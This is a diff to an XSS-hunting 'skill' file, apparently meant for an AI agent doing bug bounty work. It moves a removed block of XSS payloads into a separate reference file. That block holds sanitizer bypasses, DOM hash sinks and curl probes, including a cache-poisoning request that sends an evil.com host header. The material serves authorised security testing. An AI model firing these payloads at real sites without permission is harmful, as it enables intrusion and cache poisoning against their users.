@@ -1,6 +1,7 @@
 ---
 name: hunt-xss
-description: Hunting skill for xss vulnerabilities. Built from 174 public bug bounty reports. Use when hunting xss on any target. For markup injection that reflects raw HTML but does NOT execute JavaScript (no `<script>`/event-handler execution), see dom-clobbering-hunt; escalate here once script execution is possible.
+description: "Use when hunting XSS."
+version: 1.1.0
 sources: github, hackerone_public
 report_count: 174
 ---
@@ -171,94 +172,6 @@ $(location
 11. **Check cache poisoning** — Test if reflected XSS payloads can be cached and served to other users (especially on CDN-fronted pages), transforming reflected XSS into stored-equivalent.
 
 12. **Validate in target browser** — Always confirm in a real browser before reporting. Many payloads echo back in Burp but fail to execute in a real browser due to CSP, output encoding, framework auto-escaping, context mismatch, WAF normalization, or browser HTML-parsing differences. (Note: Chrome's XSS Auditor was removed in Chrome 78 / Oct 2019 and no shipping browser has one — never attribute a failed PoC to an "XSS auditor".)
-
----
-
-## Payload & Detection Patterns
-
-**Basic context probing:**
-```html
-aaa"bbb'ccc<ddd>eee`fff
-```
-
-**Reflected XSS — URL parameter baseline:**
-```
-?q=<script>alert(document.domain)</script>
-?q="><script>alert(1)</script>
-?utm_source=<svg onload=alert(1)>
-?redirect=javascript:alert(document.domain)
-```
-
-**Attribute context escapes:**
-```html
-" onmouseover="alert(1)
-' onmouseover='alert(1)
-`onmouseover=alert(1)
-```
-
-**SVG-based (CSP bypass):**
-```html
-<svg xmlns="http://www.w3.org/2000/svg">
-  <script>alert(document.domain)</script>
-</svg>
-```
-
-**Sanitizer bypass — math+style combo:**
-```html
-<math><style><img src=x onerror=alert(1)></style></math>
-```
-
-**Sanitizer bypass — svg+style combo:**
-```html
-<svg><style><img src=x onerror=alert(1)></style></svg>
-```
-
-**Markdown/RDoc javascript: link:**
-```markdown
-[Click me](javascript:alert(document.domain))
-```
-
-**Kroki/diagram injection:**
-```
-```kroki
-plantuml
-@startuml
-:<script>alert(1)</script>;
-@enduml
-```
-```
-
-**DOM XSS via hash/search:**
-```javascript
-// In browser console to test sink
-location.hash = '#"><img src=x onerror=alert(1)>'
-location.href = 'https://target.com/page#<script>alert(1)</script>'
-```
-
-**Grep patterns for source review:**
-```bash
-# Find dangerous sinks in JS
-grep -rn "innerHTML\|document\.write\|eval(\|setTimeout(\|location\.hash\|location\.search" --include="*.js"
-
-# Find unsafe Rails helpers
-grep -rn "html_safe\|raw(\|sanitize\|translate" --include="*.erb" --include="*.rb"
-
-# Find reflected params in responses
-grep -i "utm_source\|utm_medium\|redirect\|return_url\|callback\|next" --include="*.html" -r
-```
-
-**Curl to detect reflection:**
-```bash
-curl -sk "https://target.com/search?q=XSSCANARY" | grep -i "XSSCANARY"
-curl -sk "https://target.com/page?utm_source=XSSCANARY" | grep -i "XSSCANARY"
-```
-
-**Cache poisoning test:**
-```bash
-# Send payload then fetch with clean session to see if cached
-curl -sk "https://target.com/page?param=<script>alert(1)</script>" -H "X-Forwarded-Host: evil.com"
-curl -sk "https://target.com/page" | grep -i "evil.com"
-```
 
 ---
 
@@ -440,6 +353,13 @@ Cross-references:
 - Chains 2 through 5 terminal impact: `hunt-ato`, via `hunt-oauth` and `triage-validation`
 
 ---
+
+
+## Reference index
+
+| Topic | File |
+|---|---|
+| Payload & Detection Patterns | [references/payloads.md](references/payloads.md) |
 
 ## Related Skills & Chains
 
